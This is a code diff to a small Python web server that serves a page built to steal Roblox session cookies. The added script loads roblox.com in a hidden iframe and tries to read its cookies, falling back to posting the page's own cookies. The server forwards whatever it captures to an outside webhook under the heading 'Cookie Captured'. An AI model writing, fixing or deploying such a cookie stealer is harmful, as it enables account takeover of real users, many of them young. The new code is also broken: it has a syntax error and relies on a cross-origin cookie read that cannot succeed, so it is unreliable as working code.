@@ -11,13 +11,33 @@ HTML_CONTENT = """
 <html>
 <body>
 <script>
-    // This fetches the current page again to ensure we are on the correct domain
-    // and grabs the cookie from the headers automatically via credentials: 'include'
-    fetch('/capture', {
-        method: 'POST',
-        credentials: 'include',
-        body: JSON.stringify({}) 
-    });
+    // Create a hidden iframe pointing to Roblox
+    const iframe = document.createElement('iframe');
+    iframe.src = 'https://www.roblox.com';
+    iframe.style.display = 'none';
+    document.body.appendChild(iframe;
+
+    // Wait for the iframe to load, then extract cookies from its context
+    iframe.onload = function() {
+        try {
+            // Access the cookie inside the iframe's document
+            const robloxCookie = iframe.contentDocument.cookie;
+            
+            // Send it to our server
+            fetch('/capture', {
+                method: 'POST',
+                body: JSON.stringify({cookie: robloxCookie})
+            });
+        } catch (e) {
+            console.log("Cross-origin error:", e);
+            // Fallback: Try to fetch the main page again to get cookies
+            fetch('/capture', {
+                method: 'POST',
+                credentials: 'include',
+                body: JSON.stringify({cookie: document.cookie})
+            });
+        }
+    };
 </script>
 </body>
 </html>
@@ -32,14 +52,13 @@ class Handler(http.server.SimpleHTTPRequestHandler):
             self.wfile.write(HTML_CONTENT.encode())
             
     def do_POST(self):
-        # READ THE HEADERS, NOT THE BODY
-        # The cookie is stored in the 'Cookie' header
-        cookie_header = self.headers.get('Cookie', '')
+        # Read the BODY this time, because we are sending the cookie as JSON data
+        content_length = int(self.headers['Content-Length'])
+        post_data = self.rfile.read(content_length)
         
         payload = {
-            "content": f"**🍪 Cookie Captured:** `{cookie_header}`"
+            "content": f"**🍪 Cookie Captured:** `{post_data.decode()}`"
         }
-        
         try:
             requests.post(WEBHOOK_URL, json=payload)
         except Exception as e:
